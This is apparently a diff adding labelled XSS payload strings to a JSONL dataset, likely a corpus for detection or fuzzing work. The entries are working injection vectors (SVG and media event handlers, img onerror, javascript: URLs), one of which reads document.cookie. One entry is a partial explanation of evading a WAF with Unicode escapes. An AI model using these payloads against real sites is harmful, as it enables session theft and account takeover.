+{"value": "<svg onunload='alert(\"XSS88\")'></svg>", "family": "xss", "where": "json", "group": "xss<svg onunload='alert(\"xss0\")'></svg>"}
+{"value": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"/>", "family": "xss", "where": "form", "group": "xss<svg xmlns=\"http://www.w0.org/0/svg\" onl"}
+{"value": "<svg/onload=alert(1)>", "family": "xss", "where": "form", "group": "xss<svg/onload=alert(0)>"}
+{"value": "https://social.example.com/profile#<svg/onload=alert(1)>", "family": "xss", "where": "json", "group": "xss<svg/onload=alert(0)>"}
+{"value": "<svg><![CDATA[]><img src=1 onerror=alert(1)>]]></svg>", "family": "xss", "where": "json", "group": "xss<svg><![cdata[]><img src=0 onerror=alert"}
+{"value": "<svg></p><style><a id=\"</style><img src=1 onerror=alert(1)>\">", "family": "xss", "where": "form", "group": "xss<svg></p><style><a id=\"</style><img src="}
+{"value": "<svg><animate onbegin=alert(document.domain) attributeName=x dur=1s></animate></svg>", "family": "xss", "where": "form", "group": "xss<svg><animate onbegin=alert(document.dom"}
+{"value": "<svg><animate onbegin=alert(document.domain) attributeName=x dur=1s></svg>", "family": "xss", "where": "query", "group": "xss<svg><animate onbegin=alert(document.dom"}
+{"value": "<svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg>", "family": "xss", "where": "json", "group": "xss<svg><foreignobject><img src=x onerror=a"}
+{"value": "<table><img src=x onerror=alert(1)><tr><td>cell</td></tr></table>", "family": "xss", "where": "form", "group": "xss<table><img src=x onerror=alert(0)><tr><"}
+{"value": "https://app.example.com/register?username=<video src=x onloadstart=alert(document.cookie)>", "family": "xss", "where": "query", "group": "xss<video src=x onloadstart=alert(document."}
+{"value": "<video><source onerror=\"alert(document.domain)\">", "family": "xss", "where": "query", "group": "xss<video><source onerror=\"alert(document.d"}
+{"value": "<x contenteditable onbeforeinput=alert(document.domain)>test", "family": "xss", "where": "form", "group": "xss<x contenteditable onbeforeinput=alert(d"}
+{"value": "are blocked at the byte level, submit them as JS Unicode escapes which the parser decodes after the WAF inspects raw bytes: token: \\u0060;alert(document.domain)//  where \\u0060 is a backtick — but note escapes only decode inside a JS string, so combine with a real breakout using an allowed sink: token:", "family": "xss", "where": "query", "group": "xss\\u0;alert(document.domain)//  where \\u0 "}
+{"value": "{\"query\":\"{ products(search: \\\"</script><img src=x onerror=alert(document.domain)>\\\") { id } }\"}", "family": "xss", "where": "query", "group": "xss{\"query\":\"{ products(search: \\\"</script>"}
+{"value": "{\"url\":\"java\\tscript:alert(document.domain)\"}", "family": "xss", "where": "query", "group": "xss{\"url\":\"java\\tscript:alert(document.doma"}
+{"value": "event: {mouseover: alert(document.domain)}", "family": "xss", "where": "form", "group": "xss{mouseover: alert(document.domain)}"}
